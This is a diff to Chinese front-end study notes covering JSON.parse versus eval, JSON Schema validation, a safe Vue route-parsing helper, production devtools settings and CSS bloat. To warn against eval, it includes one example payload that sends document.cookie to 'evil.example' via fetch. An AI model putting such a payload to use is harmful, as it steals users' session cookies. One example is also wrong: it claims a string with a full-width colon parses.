@@ -377,6 +377,374 @@ JSON.parse('{"a":1}',(key,value)=>{
     // 认为解析失败
   }
 ```  
++ `JSON.parse`只校验**`JSON`语法**，不校验业务字段和类型，`scheme`校验要另做。  
+`JSON.parse`只负责"文本->JS值"的语法解析  
+`JSON.parse`只检查传入字符串是否符合`JSON`语法。  
+```javascript
+  const data = JSON.parse('{"id": "abc", "age": "18"}');
+```
+语法完全合法，`JSON.paese`会成功。  
+但如果要求:
+```typescript
+{
+  id:number;
+  age:number;
+}
+```  
+那这个数据就是不符合业务要求的。`JSON.parse`不会帮你发现这个问题。
++ 不要用`eval`解析`JSON`;`JSON.parse`只解析数据，不执行代码，更安全。
+`eval`是把字符串当成`JavaScript`程序来运行；
+`JSON.parse`是把字符串当成`JSON`数据来读取。  
+`eval`为什么危险？  
+`eval("……")`会把括号里的字符串当作`JavaScript`代码执行。比如：  
+```javascript
+  eval("1 + 1"); // 2  
+  eval("alert('hello')"); // 会真的弹出 alert   
+```  
+如果你这样解析 `JSON`:  
+```javascript
+const text = '{"name":"Alice","age":18}'
+const obj = eval("("+ text +")");
+```  
+普通`JSON`看起来没问题。但问题是：**只要字符串中混入了`JavaScript`代码**，`eval`就会执行它。 
+例如恶意字符串：  
+```javascript
+const evil = '{"name":alert("你被攻击了")}';
+eval("("+ evil +")"); // alert 会被执行
+```  
+更危险的可能是：  
+```javascript
+'{"x":fetch("https://evil.example/?cookie="+ document.cookie)}'
+```  
+`eval`会执行 `fetch`,把`cookie`发出去。也就是说，**数据被当成了代码执行**。  
+`eval`还能访问当前作用域变量、修改变量、调用函数、执行任意表达式，所以解析来自用户输入、网络接口、第三方存储的`JSON`时非常危险。  
+
+`JSON.parse`"只解析数据，不执行代码"是什么意思？  
+`JSON.parse`只接受严格的`JSON`语法：  
+```javascript  
+  JSON.parse('{"name":"Alice","age"：18}');
+  // {name:"Alice",age:18}
+```  
+它做的事情是：按照`JSON`语法规则，把字符串解析成`JavaScript`的对象、数组、字符串、数字、布尔值或`null`。   
+它不会把字符串里的内容当作程序运行。  
+例如：  
+```javascript
+JSON.parse('"alert(1)"');
+// 返回字符串"alert(1)",不会执行 alert
+```  
+而：  
+```javascript
+eval('"alert(1)"');
+//也只是字符串表达式，返回"alert(1)",这里不执行  
+```  
+但如果：  
+```javascript
+eval('alert(1)');
+// 会执行 alert
+```  
+再看：  
+```javascript
+JSON.parse('alert(1)');
+// 报错：Unexpected token 'a'，因为 alert(1) 不是合法 JSON
+```  
+`JSON.parse` 遇到函数调用、表达式、单引号、注释、尾逗号等非法 JSON 会直接抛错，而不是执行。  
+
+3.对比示例
+合法`JSON`:  
+```javascript
+const json = '{"name":"Alice","age":18}';
+JSON.parse(json); // { name: "Alice", age: 18 }
+eval("(" + json + ")"); // 也能得到对象，但方式危险
+```  
+恶意内容：  
+```javascript
+const evil = '{"name":(function(){ alert("xss"); return "Alice"; })()}'
+JSON.parse(evil);
+// 报错，因为函数表达式不是合法 JSON
+eval("("+ evil +")");  
+// 会执行里面的函数，弹出 alert  
+```  
+再比如：  
+```javascript
+  JSON.parse('1+1'); // 报错  
+  eval('1+1') // 2 
+```  
+这就能看出：  
++ `eval`：字符串是代码，可以计算、调用函数、执行副作用。  
++ `JSON.parse`：字符串是数据，只按`JSON`规则转成值。  
+
+4.为什么说`JSON.parse`更安全？  
+因为即使字符串里有恶意代码形式，只要它不是合法`JSON`,`JSON.parse`就只报错，不会执行。  
+```javascript
+JSON.parse('{"a":alert(1)}');
+// 报错，不会执行 alert
+```  
+而`eval`会把它代码执行。  
+所以原则是：  
+> 解析`JSON`数据时，用`JSON.parse`;不要用`eval`。  
+
+5.需要注意的边界  
+`JSON.parse`更安全，但不是"解析后就可以随便用"。解析出来的数据仍要校验和正确使用，例如：  
++ 不要把不可信字符串直接塞进`innerHTML`,否则仍可能有`XSS`。  
++ 不要盲目合并对象，注意原型污染风险。  
++ `JSON.parse`的第二个参数`reviver`是你自己提供的函数，不是输入字符串里的代码；但`reviver`里也不要乱执行不可信逻辑。  
+
+总结一句话：  
+> `eval`会把字符串当程序执行，`JSON`里一旦混入恶意代码就可能被执行；`JSON.parse`只按`JSON`语法读取数据，非法代码会报错而不是执行，因此解析`JSON`应该用`JSON.parse`。   
+
+
+
+
+
+ 
+
+
+
+
+
+
+
+
+什么是`schema`校验？  
+`schema`**校验**就是：用一份"数据结构和规则描述"，去验证某个数据是否满足这些规则。  
+这个`schema`可以理解成"数据契约"，描述：  
++ 有哪些字段
++ 哪些字段必填
++ 每个字段是什么类型  
++ 是否允许额外字段  
++ 枚举值
++ 数值范围  
++ 字符串格式  
++ 数组元素类型
++ 嵌套对象结构  
++ 字段之间的依赖关系等  
+
+例如用`JSON Schema`描述一个用户：  
+```json
+{
+  "type":"object", // 必须是对象
+  "required":["id","name","age"], //必须有id、name、age
+  "properties":{
+    "id":{"type":"integer"},  // id 必须是整数
+    "name":{"type":"string","minLength":1}, // name 必须是非空字符串
+    "age":{"type":"integer","minimum":0}, // age 必须是非负整数
+    "email":{"type":"string","format":"email"}, // email 如果存在，必须是邮箱格式
+    "status":{
+      "type":"string",
+      "enum":["active","disable"] // status 只能是active或disabled
+    }
+  },
+  "additionalProperties":false // 不允许出现未定义的额外字段
+}
+```  
+// AJV 然后用检验库去验证
+```javascript
+import Ajv from "ajv"; // AJV 是目前 `JavaScript/Node.js`生态中速度最快的`JSON Schema`校验库之一，全称是 Another JSON Schema Validator
+const ajv = new Ajv();
+const validate = ajv.compile(schema);
+const data = JSON.parse('{"id": "abc", "name": "", "age": -1}');  
+const ok = validate(data);
+if(!ok){
+  console.log(validate.errors);
+} 
+```  
+这里`JSON.parse`会成功，但`schema`校验会发现：  
++ `id`应该是`integer`，但实际是`string`  
++ `name`不能为空
++ `age`不能小于0  
+
+> 一句话总结：  
+> `JSON.parse`管的是：  
+> 这段文本是不是合法`JSON`？
+> `schema`校验管的是：  
+> 解析出来的数据，是否符合我们业务约定的字段、类型和规则?  
+
+所以典型流程是：
+```javascript
+const raw = '{"id":1,"name":"Tom"}';
+// 第一步：语法解析  
+const data = JSON.parse(raw);
+// 第二步：业务/schema 校验  
+const valid = validate(data);
+if(!valid){
+  throw new Error("数据不符合 schema")
+}
+```  
+另外要注意：`TypeSCript`类型只在编译期检查，不能替代运行时`schema`校验。来自接口、文件、用户输入、消息队列的`JSON`，运行时仍然需要检验。
+
+
+
+##### 解决方案  
+抽公共处理函数  
+```javascript
+  /**
+   * 解析路由 query 里的 info（URL 编码过的 JSON 串）。
+   * 三种坏输入统一降级为 fallback，绝不向上抛异常：
+   *   1. 参数缺失（直接打开路由/分享链接被裁参数）→ decodeURIComponent(undefined) 得到 "undefined"
+   *   2. 编码不合法（二次编码、被截断、含裸 %）→ URIError
+   *   3. 内容不是合法 JSON 或被篡改 → SyntaxError
+   * 之所以必须在这里兜住：调用点全在 Vue 类组件的字段初始化器里，
+   * 异常发生在实例构造期，Vue 捕不到，表现是整页内容区不再渲染，而不是局部报错。
+   * fallback 必须是对象：调用方会直接读 studioId/streamId，返回 null/undefined 会二次崩。
+   */
+  export const parseRouteInfo = (rawInfo,fallback = {}) => {
+    if(rawInfo === undefined || rawInfo === null || rawInfo === ""){
+      return fallback;
+    }
+    try {
+      const parsed = JSON.parse(decodeURIComponent(rawInfo));
+      // 合法 JSON 但不是对象（"123"、"null"、'"abc"'）同样不可用，按失败处理
+      return parsed && typeof parsed === "object" ? parsed : fallback;
+    } catch(error){ 
+      console.error("[parseRouteInfo] info 参数解析失败，已降级：",rawInfo,error);
+      return fallback;
+    }
+  }
+```
+之前写法，可能有两种情况，url被编码两次，也有单次编码的情况，所以以上方案应该优化，现在上面的会强制解码两次。  
+“先直接 parse，失败再 decode 重试”的顺序，在入口编码层数不一致的背景下是正确且必要的折中。
+```javascript
+// 优化版
+/**
+ * 解析路由 query 里携带的 info（业务上下文对象），解析不出来时返回 fallback，绝不抛异常。
+ * 必须兜住三类坏输入：info 缺失（decodeURIComponent(undefined) 得到"undefined"）、
+ * URL 编码被破坏(`URIError`)、内容被篡改或不是合法 JSON(SyntaxError)。  
+ * 之所以必须在这里兜、而不是各页面 try/catch：调用点都是Vue类组件的字段初始化器，
+ * 异常发生在实例构造期，Vue 捕不到，表现不是局部报错而是整个内容区不再渲染。
+ * 
+ * 顺序必须是"先直连 parse、失败再 decode重试"，不能反过来：
+ * $route.query.info 的编码层数取决于入口——Home 用 {query：{info}} push（值已 encode 过，
+ * router 又 encode 一层，是双编码），组件拿到 %7B%22……；左侧菜单是拼好的字符串 path (单编码)，
+ * 组件拿到的已是 JSON 原文。先 decode 会让单编码入口多解一层，
+ * 内容含字面 % 时既会抛 URIError，也会静默改写数据（%41——>A）。
+ * 
+ * @param {string|string[]|null|undefined} rawInfo $route.query.info 原始值  
+ * @param {Record<string,any>}[fallback] 降级值，传字面量，不要放嵌套对象（只做浅拷贝） 
+ * @returns {Record<string,any>} 解析出的对象，或fallback 的浅拷贝
+ */
+export const parseRouteInfo = (rawInfo,fallback={})=>{
+  const raw = Array.isArray(rawInfo) ? rawInfo[0]:rawInfo;
+  if(raw === undefined || raw === null || raw === ""){
+    // 故意不告警：pushContent 的正常入口本就不带 info,每次都报会淹没真正的失败  
+    return Object.assign({},fallback);
+  }
+  // try 只包 JSON.parse 一句，不把类型判断/返回值拼装放进来，
+  // 否则函数自身的笔误也会被当成"参数解析失败"吞成静默全降级  
+  const tryParse = text => {
+    try {
+      return JSON.parse(text); // 合法输入不可能返回 undefined，可安全作失败哨兵
+    } catch(error){
+      return undefined;
+    }
+  };
+  const degrade = reason => {
+    // 只打前 60 字符，坏链接的 info 可能很长（含中文标题、跳转 URL），整串会刷屏   
+    console.warn(`[parseRouteInfo] info 解析失败，已降级(${reason})：${String(raw).slice(0,60)}`);
+    return Object.assign({},fallback);
+  }
+  let parsed = tryParse(raw);
+  if(parsed === undefined){
+    let decoded;
+    try {
+      decoded = decodeURIComponent(raw);
+    } catch(error){
+      return degrade(`URL 解码失败：${error.message}`);
+    }
+    parsed = tryParse(decoded);  
+    if(parsed === undefined){
+      return degrade("内容不是合法 JSON");
+    }
+  }
+  // 合法 JSON 但不是对象(123、null、'"abc"'）同样不可用;  
+  // 数组放行——读不存在的属性只得到 undefined，不会二次崩  
+  if(parsed === null  || typeof parsed !== "object"){
+    return degrade("内容不是对象");
+  }
+  return parsed;
+}
+```  
+```javascript
+  // 改前
+  info = JSON.parse(decodeURIComponent((this as any).$route.query.info));
+  // 改后
+  info = parseRouteInfo((this as any).$route.query.info, { studioId: "", streamId: "" })
+```  
+
+
+
+#### 3.Vue devtools 工具配置问题  
+1.`Vue.config.devtools` 本身是什么
+// main.js   
+```javascript
+  Vue.config.devtools = true;
+```  
+> Vue2 全局开关："允许 `vue-devtools` 扩展接管/检查这个`Vue`实例"。
+> 这个选项的默认值本来就跟随构建环境——开发环境默认为 true,生产构建默认为 false。  
+
+之前产生的问题，在`main.js`硬写成`Vue.config.devtools = true`,等于把生产包的这条通道强行打开了：装了
+`vue-devtools`扩展的人在生产环境也能看到`Vue`面板、组件树、组件`data`、以及 `Vuex`的 state，**并且可以在
+面板里直接编辑这些值**。  
+
+2.改成`process.env.NODE_ENV !== "production"`
+恢复"跟随环境"的语义：只有非生产构建才允许`devtools`。
+打包时`process.env.NODE_ENV`会被替换成字面量，生产包编译出来就是`Vue.config.devtools = false`。
+顺带还省掉生产包里的`devtools`开销（它会 `hook` 每个组件实例的 `events`）。
+
+删掉 `Vue.config.devtools = true` 后，等价于使用`Vue.config.devtools = process.env.NODE_ENV !== "production"`。
+
+
+
+
+#### `CSS`瘦身,整份 Element 主题被重复编译 N 次（N = SFC 数量）
+CSS `6.69MB`，其中 `app.css` 单文件 4.08MB —— 首屏白屏的主因之一。  
+```plaintext
+  vue.config.js L22  prependData: @import "~@/assets/css/style.scss"
+          ↓ 被注入到每一个 .vue 的 scoped style 里
+  style.scss  →  @import element-variables.scss
+          ↓
+  element-variables.scss  →  @import "~element-ui/packages/theme-chalk/src/index"
+          ↓
+  整份 Element 主题被重复编译 N 次（N = SFC 数量）
+```  
+##### 问题分析
+注入链现在是这样一条直线： 
+```javascript
+ css:{loaderOptions:{scss:{prependData:`@import "~@/assets/css/style.scss";`}}}
+```  
+——> style.css 只有三行：`reset + global.scss + element-variables.scss`  
+——> `assets/css/element-variables.scss` 最后一行是 `@import "~element-ui/packages/theme-chalk/src/index"` （**整份 `Element`主题源码**）
+
+需要理解的3个机制  
+（1）**`prependData`不是"全局注入一次"，而是"每个`style`块前面粘贴一段源码"**  
+它的语义是字符串拼接：每个`sass`入口源码 = prependData + 你的样式。所以只要
+`prependData`里出现了会产生`CSS`规则的内容，就等于这份内容被复制了N份。变量和mixin 不会产生规则，所以可以放；`@import theme-chalk` 是纯规则，方进去就是灾难。  
+
+（2）粘进去的内容会跟组件样式一起被 `scoped` 处理  
+这是最反直觉的一点：它拼在`<style lang="scss" scoped> `内部，所以产出的每条选择器都会被`vue-loader`追加`[data-v-xxx]`。`Element`的`.el-button{……}`变成`.el-button[data-v-xxx]{……}`，而`el-button`组件内部节点上没有那个属性——>**规则根本中不了**。这解释了为什么`global.scss`里几乎每条都要`!important`才能生效——它们在跟自己的`scoped`属性打架。  
+  
+现在系统中，实际引入了两次 
+```css
+/* 改变主题色变量 */
+$--color-primary:#409EFF;
+
+/* 改变 icon 字体路径变量，必需 */
+$--font-path: '~element-ui/lib/theme-chalk/fonts';
+
+@import "~element-ui/packages/theme-chalk/src/index";
+```
+一次是 `prependData——>@import "~@/assets/css/style.scss"`——>`@import element-variables.scss`——>`~element-ui/packages/theme-chalk/src/index`  
+第二次是 `main.ts` 中`import "./plugins/element.js"`——>`import "../element-variables.scss";`  
+两个文件`diff`下来，只有**注释文案、颜色大小写、末尾换行**。  
+
+
+
+
+
+##### 改法（按顺序）：
+`prependData` 只保留变量（`element-variables.scss` 中 `$--color-primary` 那一小段），移除对 `theme-chalk` `index` 的 `import`
+`Element` 主题改为在 `main.ts` 里全量引入一次（`import "element-ui/lib/theme-chalk/index.css"`），或深度定制时单独建一个 `element-theme.scss` 在入口引一次
+`style.scss` 里的全局样式/工具类移到入口，不再靠 `prependData` 注入
+预期：`app.css` 从 `4MB` 量级降到 `300KB` 内，总 `CSS` 从 `6.69MB` 降到 `1MB` 以下
 
 
 
@@ -411,12 +779,12 @@ JSON.parse('{"a":1}',(key,value)=>{
 
 核心区别是：哪些**字符会被编码/解码**。
 
-| 函数 | 作用 | 不编码/不解码的字符 | 典型用途 |
-| --- | --- | --- | --- |
-| `encodeURI(str)` | 编码完整 URI | 字母数字和 `; , / ? : @ & = + $ # - _ . ! ~ * ' ( )` | 编码整个 URL，保留 URL 结构 |
-| `decodeURI(str)` | 解码完整 URI | 不会解码 URI 保留字符的转义，如 `%3F`、`%2F`、`%23` 等 | 配合 `encodeURI` |
-| `encodeURIComponent(str)` | 编码 URI 组件 | 字母数字和 `- _ . ! ~ * ' ( )` | 编码 query 参数值、路径段、表单值 |
-| `decodeURIComponent(str)` | 解码 URI 组件 | 会解码所有合法 `%XX` 序列 | 配合 `encodeURIComponent` |  
+| 函数                      | 作用          | 不编码/不解码的字符                                    | 典型用途                          |
+| ------------------------- | ------------- | ------------------------------------------------------ | --------------------------------- |
+| `encodeURI(str)`          | 编码完整 URI  | 字母数字和 `; , / ? : @ & = + $ # - _ . ! ~ * ' ( )`   | 编码整个 URL，保留 URL 结构       |
+| `decodeURI(str)`          | 解码完整 URI  | 不会解码 URI 保留字符的转义，如 `%3F`、`%2F`、`%23` 等 | 配合 `encodeURI`                  |
+| `encodeURIComponent(str)` | 编码 URI 组件 | 字母数字和 `- _ . ! ~ * ' ( )`                         | 编码 query 参数值、路径段、表单值 |
+| `decodeURIComponent(str)` | 解码 URI 组件 | 会解码所有合法 `%XX` 序列                              | 配合 `encodeURIComponent`         |
 
 #### `JSON.parse()`常见语法错误  
 ```javascript
@@ -468,4 +836,64 @@ JSON.parse('{"a":1}',(key,value)=>{
 > "文本格式就是字符串的意思吗？"——不是，但文本格式的数据通常以字符串形式存在和传输。  
 
 
+
+#### 什么是`schema`校验？  
+
+`schema`,它的核心含义可以概括为**一种用于描述事物结构、组织或框架的抽象蓝图或模型**。  
+
+
+### 总结 
+出现这些问题的原因，核心不在于“个人知识点太单薄”，而在于这个项目**缺少了前端工程化中至关重要的“防御层”和“规范层”**。
+
+> 关键不是"知识储备够不够"，而是：**我能不能把"不知道"变成可发现、可拦截、可复盘**的机制。  
+
+一个人写代码，很容易陷入“能跑就行”的惯性，而 `JSON.parse` 不兜底、`next()` 遗漏、`devtools` 未关闭这些问题，恰恰是“运行时侥幸”的典型症状——它们平时不报错，但在边界输入或特定路径下就会直接导致白屏或安全暴露。  
+结合以上遇到的具体问题，梳理一下**如何系统性地提升**，以及**如何在项目层面建立防护**。  
+你列出的每一个点，背后都对应着一个可被规范化的工程维度：  
++ `JSON.parse` 与 `decodeURIComponent` 无 `try/catch`：这是信任了外部输入。`JSON.parse` 遇到非法 `JSON` 会直接抛出 `SyntaxError` 并中断执行；`decodeURIComponent` 遇到格式错误的百分号编码（尤其是双重编码后的 %25...）会抛出 `URIError`，这正是白屏的常见元凶。  
++ `URL` 编码一次/两次不一致：这是缺少统一的编码契约。双重编码通常发生在“已经编码的 URL 被再次 `encodeURIComponent`”的场景，结果 `%` 被编码成 `%25`，服务端或前端解码时对不上。  
++ `router.beforeEach` 分支缺 `next()`：这是控制流覆盖不全。`Vue Router` 官方明确要求 `next` 在每条逻辑路径上严格调用一次，遗漏会导致导航永久挂起，页面卡住。  
++ `Vue.config.devtools = true` 留在生产代码中：这是环境配置未分离。生产环境应关闭 `DevTools`，否则会暴露内部状态和调试钩子，扩大攻击面。  
+
+保障系统，可以从三个动作入手：  
+（1）建立"边界与错误"的默认反射  
+写任何涉及外部数据或解析的代码时，先问自己：“如果输入是坏的、空的、重复的，会发生什么？” 对于 `JSON.parse`，养成 `try/catch` + 结构校验的习惯；对于解码，可以封装一个安全解码函数，失败时回退到原始值或默认值，而不是让异常冒泡到顶层。这不是“知识点多”，而是防御性编程的肌肉记忆。
+（2） 用“路由守卫清单化”对抗分支遗漏  
+`beforeEach` 里分支多时，靠肉眼检查 `next()` 极易出错。两个实操方法： 
+
++ 统一使用  `return` 风格：现代 `Vue Router` 更推荐 `return false` / `return true` / `return '/path'` 而非 `next()`，减少遗漏点。 
++ **每个分支结束时显式收口**：如果必须用 `next()`，在每个 `if/else`、`try/catch`、`switch` 的末尾都加上 `return next()`，并加日志验证“`guard end`”是否每条路径都触达。  
+（3） 把“环境意识”刻进习惯  
+任何调试配置（`devtools`、`productionTip`、`debug`、`silent`）都不应该硬编码在业务源码里。正确做法是在入口文件用 `process.env.NODE_ENV` 条件包裹，或利用构建工具（`Vue CLI / Vite`）的生产模式自动关闭。代码里看到裸写的 `Vue.config.xxx = true`，就应该警觉。
+
+**知识储备决定"下限"，工程机制决定"上限"**。 
+**把"我不知道"变成"我可以验证"**  
+**建立"领域检查清单"，而不是依赖记忆**  
+不需要记住所有坑，但可以针对高频风险领域列清单：
+  + 数据解析：`JSON.parse`、`decodeURIComponent`、`localStorage`读取——>是否`try/catch`+结构检验？
+  + 路由：传参用对象还是字符串?编码责任方是谁?`beforeEach`每条分支是否`next/return`?  
+  + 环境配置：`devtools`、`debug`、`productionTip`是否被`NODE_ENV`包裹？  
+  + 外部输入：`URL`参数、接口返回、用户输入——>是否做了兜底？  
+  清单不需要多，但每次 `Code Review` 和自测都过一遍。清单就是“外部记忆”。  
+**用工具和流程兜底，弥补个人盲区**  
+  + 单元测试：针对`safeJsonParse`、路由守卫、编码函数写用例，覆盖非法输入、双重编码、缺`next`的分支。
+  + `E2E/冒烟测试`：关键路径跳转跑一遍，白屏类问题很容易暴露。
+  + `ESlint/自定义规则：`禁止裸`JSON.parse`、禁止源码硬编码`devtools=true`、要求`beforeEach`分支收口（至少用lint提醒）。  
+  + 构建产物扫描：上线前 grep `devtools`、`debug`、`console.log`。  
+  + `code Review`清单：把"编码责任方""异常兜底""环境开关"列为必查项。  
+
+这些机制的意义是：**即使你不知道某个坑，工具和流程也会替你问一句"这里安全吗"？ **  
+**每次踩坑后沉淀成"项目规则"**  
+发现`Vue Router`会自动编码，不要只停留在"我知道了"。把它写成项目规范：  
+
+> 路由传参统一用对象形式并传原始值；只有手动拼接字符串时才调用 `encodeURIComponent；`读取时统一 `safeDecode`。  
+再比如：  
+> 所有`JSON.parse`必须走`safeJsonParse`；所有`beforeEach`分支必须显式`return next()`或`return false/true/path`。  
+
+坑 → 规则 → 封装/测试/审查项，这样同一个坑不会踩第二次，团队新人也不需要靠“知识储备够”来避免    
+**不要用“全知”要求自己**
+
+前端框架的隐式行为很多，文档也不会把所有边界讲透。“报错才知道”是正常的起点，但成熟的做法是：报错一次，就把它变成一条检查项或一个安全封装。知识储备可以慢慢补，但防御性编程习惯、验证习惯、清单和自动化，才是让你在知识盲区下也不容易出大问题的东西。  
+
+> **知识不够确实会踩坑，但工程体系能让坑在造成白屏之前被拦住。** 你不需要知道所有坑，你需要知道“哪些地方容易有坑，以及怎么让它们暴露出来”。   
 
